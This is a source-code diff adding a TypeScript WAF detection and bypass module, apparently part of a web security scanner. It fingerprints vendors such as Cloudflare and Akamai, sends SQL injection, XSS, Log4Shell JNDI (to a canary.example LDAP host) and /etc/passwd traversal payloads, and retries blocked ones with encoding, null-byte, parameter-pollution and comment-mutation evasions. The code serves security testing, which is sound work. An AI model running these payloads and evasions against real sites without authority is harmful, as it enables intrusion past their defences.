@@ -1,0 +1,180 @@
+import {
+  type LogFn,
+  type Target,
+  type HttpResponse,
+  request,
+  calibrate,
+  isSoft404,
+  isBlockPage,
+  similarity,
+  appendQuery,
+  describeResponse,
+} from './shared.js';
+
+interface WafSignature {
+  name: string;
+  headers?: string[];
+  cookies?: string[];
+  body?: string[];
+}
+
+const SIGNATURES: WafSignature[] = [
+  { name: 'Cloudflare', headers: ['cf-ray', 'cf-request-id', 'cf-cache-status'], cookies: ['__cfduid', 'cf_clearance', '__cf_bm'], body: ['Attention Required! | Cloudflare', 'Ray ID', 'cloudflare-nginx'] },
+  { name: 'AWS WAF / ALB', headers: ['x-amzn-requestid', 'x-amzn-trace-id', 'x-amz-cf-id'], cookies: ['awselb', 'awsalb'], body: ['Request blocked', 'AWS WAF'] },
+  { name: 'Akamai', headers: ['x-akamai-request-id', 'x-akamai-transformed', 'akamai-grn'], cookies: ['ak_bmsc', 'bm_sv', 'AKA_A2'], body: ['Access Denied', 'akamai'] },
+  { name: 'Imperva / Incapsula', headers: ['x-iinfo', 'x-cdn'], cookies: ['incap_ses', 'visid_incap'], body: ['Incapsula incident ID', 'Request unsuccessful'] },
+  { name: 'F5 BIG-IP ASM', headers: ['x-wa-info', 'x-cnection'], cookies: ['TS0', 'f5_cspm', 'BIGipServer'], body: ['The requested URL was rejected', 'support ID'] },
+  { name: 'ModSecurity', headers: ['x-mod-security'], cookies: [], body: ['ModSecurity', 'Not Acceptable', 'Request rejected'] },
+  { name: 'Sucuri', headers: ['x-sucuri-id', 'x-sucuri-cache'], cookies: ['sucuri_cloudproxy_uuid'], body: ['Sucuri WebSite Firewall', 'Access Denied'] },
+  { name: 'Barracuda', headers: [], cookies: ['barra_counter_session'], body: ['Barracuda', 'You have been blocked'] },
+  { name: 'Fortinet FortiWeb', headers: [], cookies: ['FORTIWAFSID'], body: ['FortiWeb', 'The URL you requested has been blocked'] },
+  { name: 'Azure Front Door', headers: ['x-azure-ref', 'x-fd-int-roxy-purgeid'], cookies: ['ARRAffinity', 'ARRAffinitySameSite'], body: ['Azure Front Door', 'Request blocked'] },
+];
+
+const PAYLOADS = [
+  { name: 'SQL injection', value: "' OR '1'='1", sql: true },
+  { name: 'Cross-site scripting', value: '<svg/onload=alert(1)>', xss: true },
+  { name: 'Log4Shell / JNDI', value: '${jndi:ldap://authunt-canary.example/a}' },
+  { name: 'Path traversal', value: '../../../../etc/passwd' },
+];
+
+function detectPassive(res: HttpResponse | null): string[] {
+  if (!res) return [];
+  const found: string[] = [];
+  const cookies = res.setCookies.join('; ').toLowerCase();
+  for (const sig of SIGNATURES) {
+    const headerHit = (sig.headers || []).some(name => !!res.headers[name]);
+    const cookieHit = (sig.cookies || []).some(name => cookies.includes(name.toLowerCase()));
+    // Body markers alone are ambiguous (many products share "Access Denied"),
+    // so provider attribution requires a header or cookie signature.
+    if (headerHit || cookieHit) found.push(sig.name);
+  }
+  return found;
+}
+
+function looksLikeSqlError(body: string): boolean {
+  return /SQL syntax|mysql_fetch|mysqli|PostgreSQL.*ERROR|ORA-\d{4,5}|SQLite3?::|unclosed quotation mark|Microsoft OLE DB|ODBC SQL Server|SequelizeDatabaseError|PrismaClientKnownRequestError/i.test(body);
+}
+
+function normalPage(res: HttpResponse, baseline: HttpResponse | null): boolean {
+  if (!res || res.status < 200 || res.status >= 300) return false;
+  if (isBlockPage(res)) return false;
+  if (!baseline) return res.bytes.length > 100;
+  return similarity(res, baseline) >= 0.72;
+}
+
+export async function runWafDetection(target: Target, log: LogFn, opt: Record<string, any>): Promise<void> {
+  log(`[INFO] WAF Detection & Bypass Engine — signature + calibrated block analysis`);
+  log(`[TARGET] ${target.host}`);
+
+  const cal = await calibrate(target.origin, target.path, 6000);
+  const baseline = cal.target || cal.root;
+  if (!baseline) {
+    log(`[ERROR] Target unreachable.`);
+    return;
+  }
+
+  const found = new Set<string>(detectPassive(baseline));
+  log(`[ACTIVE] Phase 1: passive header/cookie signatures`);
+  if (found.size) log(`[INFO] WAF/CDN signatures: ${[...found].join(', ')}`);
+  else log(`[INFO] No passive WAF signature in headers or cookies.`);
+
+  if (opt.level === 'passive') {
+    log(`[DONE] Passive WAF assessment complete.`);
+    return;
+  }
+
+  log(`[ACTIVE] Phase 2: active block detection (payload is only reported when the target actually blocks it)`);
+  const deadline = Date.now() + 45_000;
+  let blockedCount = 0;
+  let bypassCandidates = 0;
+
+  for (const payload of PAYLOADS) {
+    if (Date.now() >= deadline) {
+      log(`[INFO] Time budget reached; remaining WAF payloads were skipped.`);
+      break;
+    }
+    const standardUrl = appendQuery(target.url.toString(), 'waf_test', payload.value);
+    const standard = await request(standardUrl, { timeoutMs: 5000 });
+    if (!standard) {
+      log(`[DEBUG] ${payload.name}: no response`);
+      continue;
+    }
+
+    const blocked = isBlockPage(standard);
+    if (!blocked) {
+      log(`[INFO] ${payload.name}: no WAF block observed (HTTP ${standard.status}); this is not evidence of a bypass.`);
+      continue;
+    }
+
+    blockedCount++;
+    const activeSignatures = detectPassive(standard);
+    activeSignatures.forEach(name => found.add(name));
+    if (activeSignatures.length) {
+      log(`[WARN] ${payload.name} blocked (HTTP ${standard.status}) by ${activeSignatures.join(', ')}.`);
+    } else {
+      log(`[WARN] ${payload.name} blocked (HTTP ${standard.status}) by a generic security page; the provider is not identifiable from headers or cookies.`);
+    }
+
+    // Only test evasions against a rule that actually blocked us. The operator
+    // picks the primary evasion, and we always include one mutation variant so
+    // a single generic rule is not mistaken for a bypass.
+    const encoding = String(opt.encoding || 'double');
+    const variants: Array<{ name: string; res: HttpResponse | null }> = [];
+    const queryUrl = (value: string) => `${target.origin}${target.path}${target.path.includes('?') ? '&' : '?'}waf_test=${value}`;
+
+    if (encoding === 'json') {
+      variants.push({
+        name: 'JSON body encapsulation',
+        res: await request(target.url.toString(), {
+          method: 'POST',
+          timeoutMs: 5000,
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ waf_test: payload.value, nested: { value: payload.value } }),
+        }),
+      });
+    } else if (encoding === 'unicode') {
+      const unicode = payload.value.replace(/[<>'"()]/g, char => `%u${char.charCodeAt(0).toString(16).padStart(4, '0')}`);
+      variants.push({ name: 'unicode obfuscation', res: await request(queryUrl(unicode), { timeoutMs: 5000 }) });
+    } else if (encoding === 'null') {
+      variants.push({ name: 'null-byte encapsulation', res: await request(queryUrl(`${encodeURIComponent(payload.value)}%00`), { timeoutMs: 5000 }) });
+    } else {
+      const doubleEncoded = encodeURIComponent(encodeURIComponent(payload.value));
+      variants.push({ name: 'double URL encoding', res: await request(queryUrl(doubleEncoded), { timeoutMs: 5000 }) });
+    }
+
+    variants.push({ name: 'parameter pollution', res: await request(appendQuery(appendQuery(target.url.toString(), 'waf_test', '1'), 'waf_test', payload.value), { timeoutMs: 5000 }) });
+    variants.push({
+      name: 'case/comment mutation',
+      res: await request(appendQuery(target.url.toString(), 'waf_test', payload.sql ? "'/**/OR/**/'1'='1" : payload.value.replace(/script/gi, 'ScRiPt')), { timeoutMs: 5000 }),
+    });
+
+    for (const variant of variants) {
+      if (Date.now() >= deadline) break;
+      if (!variant.res) continue;
+      if (!normalPage(variant.res, baseline)) {
+        log(`[DEBUG] ${payload.name} / ${variant.name}: still blocked (HTTP ${variant.res.status}).`);
+        continue;
+      }
+      if (isSoft404(variant.res, cal)) {
+        log(`[DEBUG] ${payload.name} / ${variant.name}: reached a soft-404 page, not the application.`);
+        continue;
+      }
+
+      bypassCandidates++;
+      if (payload.sql && looksLikeSqlError(variant.res.body)) {
+        log(`[HIGH] WAF rule bypassed and SQL error disclosed via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
+      } else if (payload.xss && variant.res.body.includes(payload.value)) {
+        log(`[HIGH] WAF rule bypassed and payload reflected unescaped via ${variant.name} (${payload.name}) | ${describeResponse(variant.res)}`);
+      } else {
+        log(`[MEDIUM] WAF rule bypass candidate via ${variant.name}: the request reached the application instead of the block page (${payload.name}) | ${describeResponse(variant.res)}`);
+      }
+    }
+  }
+
+  if (blockedCount === 0) {
+    log(`[INFO] No payload was blocked. The target may have no WAF, may be in monitor-only mode, or may only inspect specific parameters.`);
+  }
+
+  log(`[DONE] WAF engine complete: ${found.size} signature(s), ${blockedCount} blocked payload(s), ${bypassCandidates} bypass candidate(s).`);
+}
